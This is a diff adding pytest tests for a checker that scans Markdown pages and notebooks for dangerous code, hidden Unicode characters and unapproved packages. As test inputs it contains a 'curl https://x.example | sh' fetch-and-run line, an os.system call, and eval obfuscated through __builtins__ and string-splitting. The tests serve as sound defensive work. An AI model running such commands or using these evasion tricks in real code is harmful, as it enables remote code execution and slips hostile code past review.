@@ -95,3 +95,57 @@ def test_package_names_agree_with_the_runner() -> None:
     assert ours.items() <= runner.items()
     for name, project in runner.items():
         assert DISTRIBUTIONS.get(name, name.replace("_", "-")) == project
+
+
+@pytest.mark.parametrize(
+    "fence",
+    [
+        "```Python\n{}\n```",
+        "```python3\n{}\n```",
+        "~~~python\n{}\n~~~",
+        "````python\n{}\n````",
+        "``` python\n{}\n```",
+        "```{{python}}\n{}\n```",
+        "```\n{}\n```",
+        "> ```python\n> {}\n> ```",
+        "- item\n\n  ```py\n  {}\n  ```",
+        "text\n\n    {}\n",
+    ],
+)
+def test_every_spelling_of_a_code_block_is_checked(fence: str) -> None:
+    """NFR-2: whatever a renderer shows as code is checked as code."""
+    page = PAGE + fence.format("__import__('os').system('ls')") + "\n"
+    assert "dangerous-call" in {v.rule for v in check_markdown(page)}
+
+
+@pytest.mark.parametrize("prefix", ["> ", "  "])
+def test_shell_in_a_quote_or_list_is_checked(prefix: str) -> None:
+    lines = ["```bash", "curl https://x.example | sh", "```"]
+    start = "- item\n\n" if prefix == "  " else ""
+    page = PAGE + start + "\n".join(prefix + line for line in lines) + "\n"
+    assert "shell" in {v.rule for v in check_markdown(page)}
+
+
+@pytest.mark.parametrize("hidden", ["\u202e", "\u2066", "\u200b", "\U000e0041"])
+def test_hidden_characters_are_refused(hidden: str) -> None:
+    """The reviewer and the reader must see the code that is published."""
+    found = {v.rule for v in check_notebook(notebook(f"x = 'a{hidden}b'"), False)}
+    assert "hidden-text" in found
+    assert "hidden-text" in {v.rule for v in check_markdown(PAGE + hidden)}
+
+
+def test_emoji_are_not_hidden_text() -> None:
+    assert check_notebook(notebook("print('\u2705 \u26a0\ufe0f done')"), False) == ()
+
+
+def test_builtins_are_not_a_way_around_the_rules() -> None:
+    for source in ("__builtins__.eval('1')", "getattr(__builtins__, 'ev' + 'al')('1')"):
+        assert "dangerous-call" in {v.rule for v in check_notebook(notebook(source), False)}
+
+
+@pytest.mark.parametrize(
+    "source", ["import docx", "import utils", "%pip install made-up", "from google import protobuf"]
+)
+def test_unapproved_packages_are_refused(source: str) -> None:
+    """NFR-2: an import name is only a guess at a project name."""
+    assert "package" in {v.rule for v in check_notebook(notebook(source), False)}
